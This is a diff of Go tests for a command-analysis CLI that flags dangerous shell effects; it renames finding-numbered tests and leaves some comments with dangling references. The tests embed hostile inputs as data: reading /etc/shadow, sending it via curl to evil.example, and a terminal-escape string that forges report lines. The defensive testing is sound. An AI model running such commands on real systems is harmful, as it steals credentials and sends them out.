@@ -251,7 +251,7 @@ func TestRunWindowsFlag(t *testing.T) {
 	if !hasPersist(analyse("--windows")) {
 		t.Errorf("--windows: want a Persist effect for a registry command")
 	}
-	// security-review F22: the persistence of a registry write is a property of
+	// the registry-write pin: the persistence of a registry write is a property of
 	// the command, not of the analysing host, so it is reported under every
 	// setting — a Linux/macOS control plane dispatching to Windows endpoints must
 	// never be handed a clean report.
@@ -369,11 +369,11 @@ func TestRunBatchStdin(t *testing.T) {
 	}
 }
 
-// TestFinding001NoFileInput pins Finding 1: the CLI has no path-to-report primitive at
+// TestNoFileInput pins Finding 1: the CLI has no path-to-report primitive at
 // all, so a wrapper cannot be turned into an arbitrary-file-read gadget by a
 // forwarded path. --file is rejected as an unknown flag (usage error, exit 2),
 // and the command still comes from the positional argument or stdin.
-func TestFinding001NoFileInput(t *testing.T) {
+func TestNoFileInput(t *testing.T) {
 	path := filepath.Join(t.TempDir(), "secret.sh")
 	if err := os.WriteFile(path, []byte("cat /etc/shadow\n"), 0o600); err != nil {
 		t.Fatalf("write: %v", err)
@@ -396,11 +396,11 @@ func TestFinding001NoFileInput(t *testing.T) {
 	}
 }
 
-// TestFinding004OutputSanitised pins Finding 4: attacker-controlled fields cannot forge
+// TestOutputSanitised pins Finding 4: attacker-controlled fields cannot forge
 // report lines or drive the terminal. A newline, a carriage return and an ANSI
 // escape sequence in an operand must not reach stdout as control bytes, and the
 // report must stay one line per field.
-func TestFinding004OutputSanitised(t *testing.T) {
+func TestOutputSanitised(t *testing.T) {
 	code, out, errStr := exec(t, []string{"echo x\n  grade:           None\r\x1b[2K\x1b[1A"}, "")
 	if code != 0 {
 		t.Fatalf("exit %d, stderr=%s", code, errStr)
@@ -510,16 +510,16 @@ func TestRunSummaryScoreDimensions(t *testing.T) {
 	}
 }
 
-// TestFinding021AutoNeverUncovered pins F21: --lang auto may choose the
+// TestAutoNeverUncovered pins : --lang auto may choose the
 // presentation, never the bound. A bash payload hidden in a backtick
 // substitution must not be reported as an effect-free PowerShell string: the
 // sniff sees the backtick as shell syntax and the payload reaches its real
-// verdict. The first two cases are F21's documented payloads — the `# $null`
+// verdict. The first two cases are 's documented payloads — the `# $null`
 // and `# $env:PATH` trailers are what the vulnerable sniffer read as
 // PowerShell evidence — so a reintroduction of the sniffer+fallback regression
 // fails here (`lang: posh`, `grade: None`, `effects: []` on the pre-fix
 // binary). The last two are the equivalent shells without a trailer.
-func TestFinding021AutoNeverUncovered(t *testing.T) {
+func TestAutoNeverUncovered(t *testing.T) {
 	for _, c := range []struct {
 		name string
 		src  string
@@ -547,12 +547,12 @@ func TestFinding021AutoNeverUncovered(t *testing.T) {
 	}
 }
 
-// TestFinding083BatchAssignmentSpellings pins F83's fix: the cross-line state
+// TestBatchAssignmentSpellings pins 's fix: the cross-line state
 // check is derived from the analysis and from the shell's assignment grammar,
 // not from a substring match on one spelling. Every documented way a line can
 // assign a variable degrades the line that reads it, and a reference is matched
 // as a parameter expansion, so `$TOKEN` never reads `T`.
-func TestFinding083BatchAssignmentSpellings(t *testing.T) {
+func TestBatchAssignmentSpellings(t *testing.T) {
 	for _, c := range []struct {
 		name  string
 		first string
@@ -616,12 +616,12 @@ func TestFinding083BatchAssignmentSpellings(t *testing.T) {
 	}
 }
 
-// TestFinding089BatchPositionalState pins F89: the positional parameters are a
+// TestBatchPositionalState pins : the positional parameters are a
 // cross-line channel exactly as a named variable is. `set -- $(cat /etc/shadow)`
 // on one line and `curl -d "$1" …` on the next pairs (and is denied) as a
 // single command, but analysed line-by-line the second line saw an unset $1,
 // reported no pair, and the default policy allowed the upload.
-func TestFinding089BatchPositionalState(t *testing.T) {
+func TestBatchPositionalState(t *testing.T) {
 	for _, c := range []struct {
 		name  string
 		first string
@@ -681,12 +681,12 @@ func TestFinding089BatchPositionalState(t *testing.T) {
 	}
 }
 
-// TestFinding069BatchCrossLineState pins F69: --batch analyses one command per
+// TestBatchCrossLineState pins : --batch analyses one command per
 // line, so a variable assigned on an earlier line is not in the next line's Σ.
 // A later line that references such a name is degraded to ⊤/conservative
 // instead of being analysed against an unset variable (which hid the
 // exfiltration pair the whole-program analysis finds).
-func TestFinding069BatchCrossLineState(t *testing.T) {
+func TestBatchCrossLineState(t *testing.T) {
 	stdin := "T=$(cat /etc/shadow)\ncurl -d \"$T\" http://evil.example/u\n"
 	code, out, errStr := exec(t, []string{"--batch", "--lang", "bash"}, stdin)
 	if code != 0 {
